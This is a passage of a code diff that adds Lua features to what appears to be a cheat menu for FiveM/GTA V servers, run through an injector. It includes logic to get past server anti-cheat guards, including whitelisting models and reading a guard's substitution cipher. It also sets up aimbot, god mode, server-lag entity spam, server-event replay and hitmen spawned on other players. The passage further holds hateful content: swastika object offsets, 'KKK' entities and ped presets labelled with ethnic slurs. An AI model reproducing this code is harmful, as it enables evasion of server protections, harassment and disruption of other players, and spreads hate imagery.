+                return spawnLocalPreferred(vehicle, vehicleFront, vehicleBottom, heading)
+            end
+        end
+        if not guardActive and type(S) == "table" and type(S.acs) == "table" and #S.acs > 0 then
+            -- A different server guard may inspect entityCreating. Without its
+            -- own whitelist we cannot prove the network path, so stay local.
+            O.log("protection: unmodelled target; local object only")
+            return spawnLocalPreferred(vehicle, vehicleFront, vehicleBottom, heading)
+        end
+
+        local ent = guardActive and waveshieldConfig() or nil
+        if guardActive and not ent then
+            O.log("protection: target config unavailable; local object only")
+            return spawnLocalPreferred(vehicle, vehicleFront, vehicleBottom, heading)
+        end
+
+        local plan, blocked = selectPlan(vehicleFront, vehicleBottom, ent)
+        if not plan then
+            O.log("ramp: every model blocked by object policy (%d); local object", blocked)
+            return spawnLocalPreferred(vehicle, vehicleFront, vehicleBottom, heading)
+        end
+
+        state.cooldown = cooldownFor(ent)
+        state.lastSpawnAt = now
+
+        if guard then
+            local ok, why = whitelistModel(plan, guard, ent)
+            if not ok then
+                O.log("ramp: whitelist unavailable (%s); local object", tostring(why))
+                return spawnLocalPlan(plan, vehicle, heading)
+            end
+        end
+
+        local obj, id, netId, _, proof = createRamp(plan, vehicle, heading, true)
+        if obj and netId and netId ~= 0 then
+            activate(obj, id, netId, plan, vehicle, "network", proof)
+            O.log("ramp: networked object netId=%s", tostring(netId))
+            return true
+        end
+
+        -- A network create that did not return a net id made no server-side
+        -- entity. Fall back to the same geometry locally; the local path has
+        -- no entityCreating event and no policy surface.
+        O.log("ramp: network create failed; local object")
+        return spawnLocalPlan(plan, vehicle, heading)
+    end
+
+    -- Read-only diagnostics, plus one test-only expiry seam. The tick never
+    -- moves, rotates or re-grounds the prop; it only enforces liveness and TTL.
+    local function rampCheck()
+        if not state.active then return false end
+
+        if state.expiresAt > 0 and O.now() >= state.expiresAt then
+            O.log("ramp: ttl expired")
+            removeRamp()
+            return false
+        end
+
+        if state.obj == 0 or not DoesEntityExist(state.obj) then
+            -- A server-side entity filter can accept the whitelist event and
+            -- still delete the object after replication. Keep the feature
+            -- usable by replacing a vanished network prop with the same local
+            -- geometry. A local prop that disappears is not respawned: that
+            -- would fight the streamer and create an endless handle loop.
+            local wasNetwork = state.stage == "network"
+            local plan = state.plan
+            local vehicle = state.veh
+            local heading = 0.0
+            if vehicle ~= 0 and DoesEntityExist(vehicle)
+                and type(GetEntityHeading) == "function" then
+                local ok, value = pcall(GetEntityHeading, vehicle)
+                if ok and type(value) == "number" then heading = value end
+            end
+            removeRamp()
+            if wasNetwork and plan and vehicle ~= 0
+                and DoesEntityExist(vehicle) then
+                O.log("ramp: network prop vanished; local replacement")
+                if not spawnLocalPlan(plan, vehicle, heading) then
+                    O.log("ramp: local replacement failed")
+                end
+            end
+            return false
+        end
+        if state.veh == 0 or not DoesEntityExist(state.veh) then
+            removeRamp()
+            return false
+        end
+
+        -- A false attachment read is not a reason to delete a visible prop:
+        -- the attach can be pending, and the one-shot retry owns the repair.
+        if type(IsEntityAttachedToEntity) == "function" then
+            local ok, value = pcall(IsEntityAttachedToEntity, state.obj, state.veh)
+            if ok and value == false then
+                O.log("ramp: prop is no longer attached; leaving it visible")
+            end
+        elseif type(IsEntityAttached) == "function" then
+            local ok, value = pcall(IsEntityAttached, state.obj)
+            if ok and value == false then
+                O.log("ramp: prop is no longer attached; leaving it visible")
+            end
+        end
+        return true
+    end
+
+    -- Test seams. They are inert unless a harness calls them.
+    Menu.__vgd_rampTick = rampCheck
+    Menu.__vgd_rampExpire = function()
+        state.expiresAt = 1
+    end
+    Menu.__vgd_rampReset = function()
+        removeRamp()
+        state.lastSpawnAt = 0
+        state.cooldown = RAMP_MIN_COOLDOWN_MS
+    end
+    Menu.__vgd_rampCrypto = function(text)
+        local sub = substitutionFromGuard()
+        if not sub then return nil end
+        return encrypt(tostring(text), sub)
+    end
+    Menu.__vgd_rampDecrypt = function(text)
+        local sub = substitutionFromGuard()
+        if not sub then return nil end
+        local inverse = {}
+        for plain, cipher in pairs(sub) do inverse[cipher] = plain end
+        return encrypt(tostring(text), inverse)
+    end
+
+    rampFixState = state
+
+    if type(O.every) == "function" then
+        O.every("rampWatch", 500, rampCheck, O.int(0, 500))
+    end
+
+    return true
+end
+
+-- ---------------------------------------------------------------------------
+-- SEARCH CATEGORY
+--
+-- Search is an eighth main-menu page, not a filter on another page. It scans
+-- the live category tables every time a query is submitted, so rows added by
+-- another installer are searchable without a rebuild. A result is an action
+-- that focuses the original row; it never clones the row, so the feature keeps
+-- one state object and one set of callbacks.
+-- ---------------------------------------------------------------------------
+function Menu.__vgdInstallSearch()
+    local existing = findCategory("Search")
+
+    local function focusItem(category, targetTab, targetItem, targetRowKey)
+        local wantedName = type(targetItem) == "table" and targetItem.name or nil
+        local wantedType = type(targetItem) == "table" and targetItem.type or nil
+        for categoryIndex, candidate in ipairs(Menu.Categories or {}) do
+            if candidate == category then
+                for tabIndex, tabCandidate in ipairs(candidate.tabs or {}) do
+                    if tabCandidate == targetTab then
+                        local items = tabCandidate.items or {}
+                        local foundIndex = nil
+                        for itemIndex, itemCandidate in ipairs(items) do
+                            if itemCandidate == targetItem then
+                                foundIndex = itemIndex
+                                break
+                            end
+                        end
+                        -- A rebuild (the live Player List swaps its rows four
+                        -- times a second) makes the captured object stale. The
+                        -- stable row key is the identity; the name+type pair is
+                        -- the fallback for rows that do not carry one. Without
+                        -- this the result of a search silently did nothing.
+                        if not foundIndex and targetRowKey ~= nil then
+                            for itemIndex, itemCandidate in ipairs(items) do
+                                if itemCandidate.rowKey == targetRowKey then
+                                    foundIndex = itemIndex
+                                    break
+                                end
+                            end
+                        end
+                        if not foundIndex and wantedName ~= nil then
+                            for itemIndex, itemCandidate in ipairs(items) do
+                                if itemCandidate.name == wantedName
+                                    and itemCandidate.type == wantedType then
+                                    foundIndex = itemIndex
+                                    break
+                                end
+                            end
+                        end
+                        if foundIndex then
+                            Menu.CurrentCategory = categoryIndex
+                            Menu.OpenedCategory = categoryIndex
+                            Menu.CurrentTab = tabIndex
+                            Menu.CurrentItem = foundIndex
+                            Menu.ItemScrollOffset = math.max(0, foundIndex - 1)
+                            Menu.CategorySelectorY = 0
+                            Menu.CategoryScrollOffset = 0
+                            return true
+                        end
+                    end
+                end
+            end
+        end
+        return false
+    end
+
+    local tab = existing and existing.tabs and existing.tabs[1]
+    tab = tab or { name = "Search", items = {} }
+    tab.name = "Search"
+
+    local inputRow = { name = "Search features...", type = "action", onClick = function() end }
+
+    local function searchText()
+        return Menu.__vgdSearchText or ""
+    end
+
+    local function isSearchOpen()
+        if not Menu.OpenedCategory then return false end
+        local category = Menu.Categories and Menu.Categories[Menu.OpenedCategory]
+        return category ~= nil and category.name == "Search"
+    end
+
+    local function inputSelected()
+        return isSearchOpen() and tab.items and tab.items[1] == inputRow and Menu.CurrentItem == 1
+    end
+
+    local function rebuildResults()
+        local clean = searchText():gsub("^%s+", ""):gsub("%s+$", "")
+        local needle = string.lower(clean)
+        local rows = { inputRow }
+        if needle ~= "" then
+            for _, category in ipairs(Menu.Categories or {}) do
+                if category.name ~= "Main Menu" and category.name ~= "Search" then
+                    local categoryLabel = (Menu.CategoryLabels and Menu.CategoryLabels[category.name]) or category.name
+                    for _, targetTab in ipairs(category.tabs or {}) do
+                        for _, targetItem in ipairs(targetTab.items or {}) do
+                            local itemName = targetItem.name
+                            if targetItem.type and not targetItem.isSeparator
+                                and type(itemName) == "string" and itemName ~= ""
+                                and string.find(string.lower(itemName), needle, 1, true) then
+                                local categoryRef, tabRef, itemRef = category, targetTab, targetItem
+                                local rowKeyRef = targetItem.rowKey
+                                rows[#rows + 1] = {
+                                    name = itemName .. "  [" .. categoryLabel .. " / " .. targetTab.name .. "]",
+                                    type = "action",
+                                    onClick = function()
+                                        Menu.__vgdSearchText = ""
+                                        focusItem(categoryRef, tabRef, itemRef, rowKeyRef)
+                                    end,
+                                }
+                            end
+                        end
+                    end
+                end
+            end
+            if #rows == 1 then
+                rows[#rows + 1] = { name = "No feature found", type = "action" }
+            end
+        end
+        tab.items = rows
+        if Menu.CurrentItem < 1 or Menu.CurrentItem > #rows then
+            Menu.CurrentItem = 1
+        end
+        Menu.ItemScrollOffset = 0
+    end
+
+    -- Inline text capture: consumes only keys that produce text (and Backspace
+    -- while there is something to delete). Returns true when it handled a key,
+    -- so the base navigation is skipped for that single frame and hotkeys or
+    -- the A/E confirm keys never fire while the player is typing a query.
+    local function captureText()
+        if not (Susano and Susano.GetAsyncKeyState) then return false end
+        if #searchText() > 0 and Menu.IsKeyJustPressed(0x08) then
+            Menu.__vgdSearchText = searchText():sub(1, -2)
+            rebuildResults()
+            return true
+        end
+        local shift = false
+        if Susano.GetAsyncKeyState(0x10) or Susano.GetAsyncKeyState(0xA0) or Susano.GetAsyncKeyState(0xA1) then
+            shift = true
+        end
+        for i = 0x41, 0x5A do
+            if Menu.IsKeyJustPressed(i) then
+                local ch = string.char(i)
+                if not shift then ch = string.lower(ch) end
+                Menu.__vgdSearchText = searchText() .. ch
+                rebuildResults()
+                return true
+            end
+        end
+        for i = 0x30, 0x39 do
+            if Menu.IsKeyJustPressed(i) then
+                Menu.__vgdSearchText = searchText() .. string.char(i)
+                rebuildResults()
+                return true
+            end
+        end
+        if Menu.IsKeyJustPressed(0x20) then
+            Menu.__vgdSearchText = searchText() .. " "
+            rebuildResults()
+            return true
+        end
+        if Menu.IsKeyJustPressed(0xBD) then
+            Menu.__vgdSearchText = searchText() .. (shift and "_" or "-")
+            rebuildResults()
+            return true
+        end
+        return false
+    end
+
+    Menu.__vgdSearchCapture = function()
+        if inputSelected() then
+            return captureText()
+        end
+        return false
+    end
+
+    Menu.__vgdOpenSearch = function()
+        Menu.__vgdSearchText = ""
+        rebuildResults()
+        Menu.CurrentItem = 1
+        Menu.ItemScrollOffset = 0
+        return true
+    end
+
+    Menu.__vgdApplySearch = rebuildResults
+
+    -- Draw the input row as an inline field: the typed text replaces the
+    -- placeholder and a blinking caret shows while the row is focused.
+    if type(Menu.DrawItem) == "function" and not Menu.__vgdSearchDrawWrapped then
+        local baseDrawItem = Menu.DrawItem
+        Menu.DrawItem = function(x, itemY, width, itemHeight, item, isSelected)
+            if item == inputRow then
+                local shown = searchText()
+                if shown == "" then shown = "Search features..." end
+                if inputSelected() and (math.floor((GetGameTimer() or 0) / 500) % 2 == 0) then
+                    shown = shown .. "|"
+                end
+                local original = item.name
+                item.name = shown
+                baseDrawItem(x, itemY, width, itemHeight, item, isSelected)
+                item.name = original
+                return
+            end
+            baseDrawItem(x, itemY, width, itemHeight, item, isSelected)
+        end
+        Menu.__vgdSearchDrawWrapped = true
+    end
+
+    tab.items = { inputRow }
+
+    if existing then
+        existing.hasTabs = true
+        existing.tabs = existing.tabs or {}
+        existing.tabs[1] = tab
+        return true
+    end
+
+    addCategory({
+        name = "Search",
+        hasTabs = true,
+        tabs = { tab },
+    })
+    return true
+end
+
+-- ---------------------------------------------------------------------------
+-- TARGET-BOUND TOGGLES
+--
+-- A toggle that acts on Menu.SelectedPlayer is owned by that player, not by
+-- the menu. When the selected server id changes, or the player stops being
+-- live, every target-bound row is switched off and its release callback runs.
+-- The row value is reset before the callback so a failed release cannot leave
+-- the UI claiming the feature is active. Attachments are keyed by player; the
+-- table is cleared as well so a returning player cannot inherit the old one.
+-- ---------------------------------------------------------------------------
+function Menu.__vgdTargetAvailable(serverId)
+    local wanted = tonumber(serverId)
+    if not wanted then return false end
+    if type(GetActivePlayers) ~= "function" then return false end
+
+    for _, player in ipairs(GetActivePlayers()) do
+        if GetPlayerServerId(player) == wanted then
+            local ped = GetPlayerPed(player)
+            return ped ~= nil and ped ~= 0 and DoesEntityExist(ped)
+        end
+    end
+    return false
+end
+
+-- Optional target-owned resetters. A module that keeps state outside a menu
+-- row (attached props, spawned actors, a freeze handle) registers its release
+-- here once; every target change and every target loss runs it after the row
+-- sweep. The table is keyed so a re-install replaces its own callback.
+Menu.__vgdTargetResetters = Menu.__vgdTargetResetters or {}
+
+function Menu.RegisterTargetReset(name, fn)
+    if type(name) ~= "string" or type(fn) ~= "function" then return false end
+    Menu.__vgdTargetResetters[name] = fn
+    return true
+end
+
+function Menu.UnregisterTargetReset(name)
+    Menu.__vgdTargetResetters[name] = nil
+end
+
+function Menu.__vgdResetTargetFeatures(reason)
+    -- The setter guards on this flag, so a release callback can never recurse
+    -- into another selection reset while the sweep is already running.
+    Menu.__vgdResettingTarget = true
+    local reset = 0
+    local blackHoleReset = false
+
+    for _, category in ipairs(Menu.Categories or {}) do
+        for _, tab in ipairs(category.tabs or {}) do
+            for _, item in ipairs(tab.items or {}) do
+                if item.targetBound
+                    and (item.type == "toggle" or item.type == "toggle_selector")
+                    and item.value == true then
+                    item.value = false
+                    if item.name == "Black Hole" then blackHoleReset = true end
+                    if type(item.onClick) == "function" then
+                        pcall(item.onClick, false)
+                    end
+                    reset = reset + 1
+                end
+            end
+        end
+    end
+
+    if type(AttachAnims) == "table" and type(AttachAnims.stop) == "function" then
+        pcall(AttachAnims.stop)
+    end
+    if attachTargetActive then pcall(ToggleAttachTarget, false) end
+    if Menu.PlayerListSpectateEnabled then pcall(ToggleSpectate, false) end
+    if not blackHoleReset and type(Menu.__vgd_stopBlackHole) == "function" then
+        pcall(Menu.__vgd_stopBlackHole)
+    end
+
+    for name, fn in pairs(Menu.__vgdTargetResetters) do
+        local ok, err = pcall(fn, reason)
+        if not ok and type(O) == "table" and type(O.log) == "function" then
+            O.log("target: resetter %s failed: %s", tostring(name), tostring(err))
+        end
+    end
+
+    Menu.__vgdResettingTarget = false
+
+    if reset > 0 and type(O) == "table" and type(O.log) == "function" then
+        O.log("target: reset %d target-bound toggle(s) (%s)", reset, tostring(reason or "change"))
+    end
+    return reset
+end
+
+Menu.ResetTargetFeatures = Menu.__vgdResetTargetFeatures
+
+function Menu.__vgdStartTargetWatch()
+    if Menu.__vgdTargetWatch then return false end
+    Menu.__vgdTargetWatch = true
+
+    local lastTarget = Menu.SelectedPlayer
+    local missingAt = nil
+    local invalidated = false
+
+    CreateThread(function()
+        while true do
+            Wait(250)
+            local current = Menu.SelectedPlayer
+
+            if current ~= lastTarget then
+                if lastTarget ~= nil then Menu.__vgdResetTargetFeatures("target changed") end
+                lastTarget = current
+                missingAt = nil
+                invalidated = false
+            end
+
+            if current ~= nil then
+                if Menu.__vgdTargetAvailable(current) then
+                    missingAt = nil
+                    invalidated = false
+                else
+                    if not invalidated then
+                        invalidated = true
+                        missingAt = GetGameTimer()
+                        Menu.__vgdResetTargetFeatures("target unavailable")
+                    end
+                    if missingAt and (GetGameTimer() - missingAt) >= 1500 then
+                        local gone = current
+                        if Menu.SelectedPlayer == gone then
+                            Menu.__vgdSetSelectedPlayer(nil, "target left")
+                        end
+                        if type(Menu.SelectedPlayers) == "table" then
+                            for i = #Menu.SelectedPlayers, 1, -1 do
+                                if Menu.SelectedPlayers[i] == gone then
+                                    table.remove(Menu.SelectedPlayers, i)
+                                end
+                            end
+                        end
+                        lastTarget = nil
+                        missingAt = nil
+                        invalidated = false
+                    end
+                end
+            else
+                missingAt = nil
+                invalidated = false
+            end
+        end
+    end)
+
+    return true
+end
+
+-- ---------------------------------------------------------------------------
+-- LUMIA FEATURES
+--
+-- The Lumia corpus is a roleplay-side menu: tuning, wardrobe, ESP, synthetic
+-- shots, selected-player actions, mass actions and server-event replay. The
+-- loader already owns the AC-facing half, so this category only wires the
+-- missing client features on top of primitives that are already proven here:
+-- direct natives, the single O scheduler, Menu.OnRender, and the existing
+-- Menu.Action* helpers. No new resource event is emitted by the category
+-- itself, no native hook is installed, and every loop is idempotent and off by
+-- default. The event row at the bottom is an explicit operator tool: it replays
+-- a channel discovered by Susano.GetAllEvent and never invents one.
+-- ---------------------------------------------------------------------------
+local function installLumiaFeatures()
+    if type(Menu) ~= "table" or type(Menu.Categories) ~= "table" then return false end
+
+    local LF = {
+        toasts = {},
+        items = {},
+        aim = {
+            enabled = false, fov = 35.0, dist = 250.0,
+            visible = true, targetPlayers = true, targetPeds = false,
+            lastAt = 0, lastNoWeaponAt = 0,
+        },
+        self = {
+            god = false, invisible = false, stamina = false,
+            noRagdoll = false, freeze = false, noCrits = false, waterBreath = false,
+        },
+        freezeHandle = 0,
+        freezeVehicle = 0,
+        vehicleGod = false,
+        vehicleHandle = 0,
+        vehicleInvisible = false,
+        vehicleInvisibleHandle = 0,
+        easyHandling = false,
+        easyHandlingHandle = 0,
+        speedBoost = false,
+        underwaterCar = false,
+        tyreHandle = 0,
+        engineOn = false,
+        neon = false,
+        neonHandle = 0,
+        explosiveAmmo = false,
+        lastImpact = nil,
+        lastImpactAt = 0,
+        infiniteAmmo = false,
+        noReload = false,
+        tazeLoop = false,
+        hitman = false,
+        lastHitman = 0,
+        freecam = false,
+        freecamMode = nil,
+        noclip = false,
+        noclipMode = nil,
+        eventNames = {},
+        serverEvents = {},
+        serverScanned = false,
+        serverScanning = false,
+        serverLastSendAt = 0,
+        customCars = nil,
+        customCarMap = {},
+        targetFreeze = false,
+        targetFreezePed = 0,
+        targetFreezeVehicle = 0,
+        targetFreezePlayer = 0,
+        lastLagAt = 0,
+        ramToken = 0,
+        ramCooldownAt = 0,
+        ramVehicle = 0,
+        ramDriver = 0,
+        massCageObjects = {},
+        swastikaObjects = {},
+        attachedObjects = {},
+        kkkEntities = {},
+        hitmen = {},
+        hitmanConfig = {
+            method = 1, ped = 1, weapon = 3, accuracy = 75,
+            god = true, explode = false,
+            vehicle = "sultan", heli = "buzzard",
+        },
+        worldBright = false,
+        noRain = false,
+        plate = {
+            enabled = false, base = "KEWL PLATE", offset = 1,
+            veh = 0, original = nil, originalIndex = nil,
+        },
+        serverLagVehicle = false,
+        serverLagAnimal = false,
+        lagEntities = {},
+        lastLagSpawnAt = 0,
+        loops = false,
+        renderHooked = false,
+        category = nil,
+        aimBones = { 31086, 39317, 24818, 11816 },
+    }
+
+    local LF_OPTION_DEFAULTS = {
+        ["Visible Only"] = true,
+        ["Target Players"] = true,
+        ["Hear Players"] = true,
+        ["Block Controls"] = true,
+        ["Banner"] = true,
+        ["Animations"] = true,
+        ["Notifications"] = true,
+    }
+
+    local LF_COLORS = {
+        white = { 245, 245, 245 },
+        grey = { 160, 160, 170 },
+        green = { 110, 220, 140 },
+        red = { 240, 100, 105 },
+        blue = { 120, 175, 255 },
+        cyan = { 0, 220, 220 },
+    }
+
+    local LF_LSC_MODS = {
+        { "Spoilers", 0 }, { "Front Bumper", 1 }, { "Rear Bumper", 2 },
+        { "Side Skirt", 3 }, { "Exhaust", 4 }, { "Frame", 5 },
+        { "Grille", 6 }, { "Hood", 7 }, { "Fender", 8 },
+        { "Right Fender", 9 }, { "Roof", 10 }, { "Engine", 11 },
+        { "Brakes", 12 }, { "Transmission", 13 }, { "Horns", 14 },
+        { "Suspension", 15 }, { "Armor", 16 }, { "Wheels", 23 },
+        { "Back Wheels", 24 }, { "Plate Holder", 25 }, { "Vanity Plates", 26 },
+        { "Trim", 27 }, { "Ornaments", 28 }, { "Dashboard", 29 },
+        { "Dial", 30 }, { "Door Speaker", 31 }, { "Seats", 32 },
+        { "Steering Wheel", 33 }, { "Shifter Leavers", 34 }, { "Plaques", 35 },
+        { "Speakers", 36 }, { "Trunk", 37 }, { "Hydraulics", 38 },
+        { "Engine Block", 39 }, { "Air Filter", 40 }, { "Struts", 41 },
+        { "Arch Cover", 42 }, { "Aerials", 43 }, { "Trim 2", 44 },
+        { "Tank", 45 }, { "Windows", 46 }, { "Livery", 48 },
+    }
+
+    local LF_PAINT = {
+        { "Black", 0 }, { "Carbon Black", 147 }, { "Graphite", 1 },
+        { "Silver", 4 }, { "Red", 27 }, { "Torino Red", 28 },
+        { "Lava Red", 150 }, { "Orange", 38 }, { "Gold", 99 },
+        { "Yellow", 88 }, { "Lime Green", 92 }, { "Racing Green", 50 },
+        { "Midnight Blue", 141 }, { "Galaxy Blue", 61 }, { "Ultra Blue", 70 },
+        { "Schafter Purple", 71 }, { "Hot Pink", 135 }, { "Cream", 107 },
+        { "Ice White", 111 }, { "Frost White", 112 },
+    }
+
+    local LF_TINTS = {
+        { "None", 0 }, { "Pure Black", 1 }, { "Dark Smoke", 2 },
+        { "Light Smoke", 3 }, { "Stock", 4 }, { "Limo", 5 }, { "Green", 6 },
+    }
+
+    local LF_WHEELS = {
+        { "Sport", 0 }, { "Muscle", 1 }, { "Lowrider", 2 }, { "SUV", 3 },
+        { "Offroad", 4 }, { "Tuner", 5 }, { "Bike", 6 }, { "High End", 7 },
+        { "Benny's Original", 8 }, { "Benny's Bespoke", 9 },
+        { "Open Wheel", 10 }, { "Street", 11 },
+    }
+
+    local LF_NEON = {
+        { "White", 255, 255, 255 }, { "Red", 255, 0, 0 },
+        { "Blue", 0, 90, 255 }, { "Lime", 0, 255, 80 },
+        { "Yellow", 255, 220, 0 }, { "Pink", 255, 0, 180 },
+        { "Cyan", 0, 255, 255 },
+    }
+
+    local LF_WEAPONS = {
+        { "Pistol", "WEAPON_PISTOL" }, { "Combat Pistol", "WEAPON_COMBATPISTOL" },
+        { "AP Pistol", "WEAPON_APPISTOL" }, { "Micro SMG", "WEAPON_MICROSMG" },
+        { "SMG", "WEAPON_SMG" }, { "Assault Rifle", "WEAPON_ASSAULTRIFLE" },
+        { "Carbine Rifle", "WEAPON_CARBINERIFLE" },
+        { "Special Carbine", "WEAPON_SPECIALCARBINE" },
+        { "Bullpup Rifle", "WEAPON_BULLPUPRIFLE" },
+        { "Pump Shotgun", "WEAPON_PUMPSHOTGUN" },
+        { "Assault Shotgun", "WEAPON_ASSAULTSHOTGUN" },
+        { "Sniper Rifle", "WEAPON_SNIPERRIFLE" },
+        { "Heavy Sniper", "WEAPON_HEAVYSNIPER" },
+        { "Marksman Rifle", "WEAPON_MARKSMANRIFLE" },
+        { "MG", "WEAPON_MG" }, { "Combat MG", "WEAPON_COMBATMG" },
+        { "RPG", "WEAPON_RPG" }, { "Grenade Launcher", "WEAPON_GRENADELAUNCHER" },
+        { "Minigun", "WEAPON_MINIGUN" }, { "Railgun", "WEAPON_RAILGUN" },
+    }
+
+    local LF_VEHICLES = {
+        { "Adder", "adder" }, { "Zentorno", "zentorno" }, { "T20", "t20" },
+        { "Osiris", "osiris" }, { "Sultan RS", "sultanrs" },
+        { "Kuruma", "kuruma" }, { "Bati 801", "bati" },
+        { "Sanchez", "sanchez" }, { "Oppressor Mk II", "oppressor2" },
+        { "Deluxo", "deluxo" }, { "Scramjet", "scramjet" },
+        { "Toreador", "toreador" }, { "Insurgent Pick-Up", "insurgent3" },
+        { "Nightshark", "nightshark" }, { "Comet", "comet2" },
+        { "Dominator", "dominator" }, { "Buffalo", "buffalo" },
+        { "Sultan", "sultan" }, { "BMX", "bmx" }, { "Ambulance", "ambulance" },
+    }
+
+    local LF_MODELS = {
+        { "Male Freemode", "mp_m_freemode_01" },
+        { "Female Freemode", "mp_f_freemode_01" },
+        { "Business Male", "a_m_m_business_01" },
+        { "Business Female", "a_f_y_business_01" },
+        { "Cop", "s_m_y_cop_01" },
+        { "Skater", "a_m_y_skater_01" },
+    }
+
+    local LF_CUSTOM_CARS = {
+        { "Adder", "adder" }, { "Zentorno", "zentorno" }, { "T20", "t20" },
+        { "Osiris", "osiris" }, { "Sultan RS", "sultanrs" },
+        { "Kuruma", "kuruma" }, { "Bati 801", "bati" },
+        { "Sanchez", "sanchez" }, { "Oppressor Mk II", "oppressor2" },
+        { "Deluxo", "deluxo" }, { "Scramjet", "scramjet" },
+        { "Toreador", "toreador" }, { "Insurgent Pick-Up", "insurgent3" },
+        { "Nightshark", "nightshark" }, { "Comet", "comet2" },
+        { "Dominator", "dominator" }, { "Buffalo", "buffalo" },
+        { "Sultan", "sultan" }, { "BMX", "bmx" }, { "Ambulance", "ambulance" },
+        { "Police Cruiser", "police" }, { "Police Interceptor", "police2" },
+        { "Police Buffalo", "police3" }, { "FIB", "fbi" }, { "FIB SUV", "fbi2" },
+        { "Riot", "riot" }, { "Barrage", "barrage" },
+        { "Bruiser", "bruiser" }, { "Brutus", "brutus" },
+        { "Cerberus", "cerberus" }, { "Deathbike", "deathbike" },
+        { "Dominator Arena", "dominator3" }, { "Impaler", "impaler" },
+        { "Imperator", "imperator" }, { "Issi Arena", "issi3" },
+        { "Monster Truck", "monster" }, { "Nightmare", "nightmare" },
+        { "Sasquatch", "sasquatch" }, { "Zhaba", "zhaba" },
+        { "Ramp Buggy", "dune3" }, { "Phantom Wedge", "phantom3" },
+        { "Dump", "dump" }, { "Cargobob", "cargobob" },
+        { "Buzzard", "buzzard2" }, { "Savage", "savage" },
+        { "Lazer", "lazer" }, { "Hydra", "hydra" },
+    }
+
+    local LF_ATTACH_OBJECTS = {
+        { "Soccer Ball", "stt_prop_stunt_soccer_ball" },
+        { "Christmas Tree", "prop_xmas_tree_int" },
+        { "Ferris Wheel", "prop_ld_ferris_wheel" },
+        { "Barge", "prop_lev_des_barge_02" },
+        { "Container", "prop_container_03a" },
+        { "Traffic Cone", "prop_roadcone02a" },
+        { "Trash Bin", "prop_bin_08a" },
+        { "Parasol", "prop_beach_parasol_03" },
+        { "Water Cooler", "prop_watercooler" },
+        { "Barrier", "prop_sec_barier_02a" },
+    }
+
+    local LF_HIT_PEDS = {
+        { "Default Danny", "mp_m_freemode_01" },
+        { "Jew Ped", "a_m_m_hasjew_01" },
+        { "Muscle Man", "a_m_y_musclbeac_01" },
+        { "Bouncer", "s_m_y_bouncer_01" },
+        { "Union Worker", "s_m_y_construct_01" },
+        { "Crazy Arab", "mp_m_freemode_01" },
+    }
+
+    local LF_SWASTIKA_OFFSETS = {
+        { 0.0, 0.0, 10.0, 0.0, 0.0, 0.0 },
+        { 0.0, 5.0, 10.0, 0.0, 0.0, 0.0 },
+        { 0.0, -0.5, 15.0, 90.0, 0.0, 0.0 },
+        { 0.0, -0.5, 20.0, 90.0, 0.0, 0.0 },
+        { 0.0, -4.0, 21.7, 0.0, 0.0, 0.0 },
+        { 0.0, -9.0, 21.7, 0.0, 0.0, 0.0 },
+        { 0.0, -9.5, 19.5, 90.0, 0.0, 0.0 },
+        { 0.0, -9.5, 13.5, 90.0, 0.0, 0.0 },
+        { 0.0, -0.5, 27.0, 90.0, 0.0, 0.0 },
+        { 0.0, -0.5, 32.0, 90.0, 0.0, 0.0 },
+        { 0.0, -5.0, 32.6, 0.0, 0.0, 0.0 },
+        { 0.0, -10.0, 32.6, 0.0, 0.0, 0.0 },
+        { 0.0, 0.0, 21.7, 0.0, 0.0, 0.0 },
+        { 0.0, 5.0, 21.7, 0.0, 0.0, 0.0 },
+        { 0.0, 8.5, 27.0, 90.0, 0.0, 0.0 },
+        { 0.0, 8.5, 32.0, 90.0, 0.0, 0.0 },
+    }
+
+    local LF_OUTFITS = {
+        {
+            name = "Preset Outfit 1",
+            model = "mp_m_freemode_01",
+            face = { 0, 0, 0, 10 },
+            beard = { 10, 10, 1, 1 },
+            eyebrows = { 1, 10, 1, 1 },
+            hair = { 1, 0, 1, 1 },
+            tshirt = { 15, 0 },
+            torso = { 241, 0 },
+            decals = { 0, 0 },
+            arms = 0,
+            pants = { 78, 5 },
+            shoes = { 1, 2 },
+            mask = { 0, 0 },
+            bproof = { 0, 0 },
+            chain = { 0, 0 },
+            helmet = { 58, 2 },
+            glasses = { 5, 3 },
+            watches = { 3, 0 },
+            ears = { 19, 0 },
+        },
+        {
+            name = "Preset Outfit 2",
+            model = "mp_m_freemode_01",
+            face = { 0, 0, 0, 10 },
+            beard = { 10, 6, 1, 1 },
+            eyebrows = { 1, 10, 1, 1 },
+            hair = { 21, 0, 1, 1 },
+            tshirt = { 76, 1 },
+            torso = { 230, 2 },
+            decals = { 0, 0 },
+            arms = 1,
+            pants = { 4, 2 },
+            shoes = { 7, 0 },
+            mask = { 0, 0 },
+            bproof = { 0, 0 },
+            chain = { 51, 0 },
+            helmet = { -1, 0 },
+            glasses = { 5, 6 },
+            watches = { 0, 0 },
+            ears = { 0, 0 },
+        },
+        {
+            name = "Preset Outfit 3",
+            model = "mp_m_freemode_01",
+            face = { 2, 2, 2, 1 },
+            beard = { 10, 10, 1, 1 },
+            eyebrows = { 2, 10, 1, 1 },
+            hair = { 3, 0, 1, 1 },
+            tshirt = { 33, 2 },
+            torso = { 29, 2 },
+            decals = { 0, 0 },
+            arms = 20,
+            pants = { 24, 2 },
+            shoes = { 20, 0 },
+            mask = { 0, 0 },
+            bproof = { 0, 0 },
+            chain = { 26, 12 },
+            helmet = { -1, 0 },
+            glasses = { 7, 0 },
+            watches = { 3, 0 },
+            ears = { -1, 0 },
+        },
+    }
+
+    local function LFNotify(message, colour)
+        local text = tostring(message)
+        local extras = LF.extra
+        if type(extras) == "table" and extras.notifications == false then
+            O.log("lumia: %s", text)
+            return
+        end
+        local notice = type(Menu) == "table" and Menu.__vgdNotice or nil
+        if type(notice) == "table" and type(notice.push) == "function" then
+            pcall(notice.push, text, 6000, colour)
+        else
+            local c = colour or LF_COLORS.white
+            LF.toasts[#LF.toasts + 1] = {
+                text = text,
+                at = GetGameTimer(),
+                colour = c,
+            }
+            if #LF.toasts > 5 then table.remove(LF.toasts, 1) end
+        end
+        O.log("lumia: %s", text)
+    end
+
+    local function LFIsPed(ped)
+        return ped ~= nil and ped ~= 0 and DoesEntityExist(ped)
+    end
+
+    local function LFFindRow(categoryName, tabName, itemName)
+        local lists = { Menu.Categories or {}, Menu.ExtraCategories or {} }
+        for l = 1, #lists do
+            local list = lists[l]
+            for i = 1, #list do
+                local category = list[i]
+                if type(category) == "table" and category.name == categoryName
+                    and type(category.tabs) == "table" then
+                    for t = 1, #category.tabs do
+                        local tab = category.tabs[t]
+                        if type(tab) == "table" and tab.name == tabName
+                            and type(tab.items) == "table" then
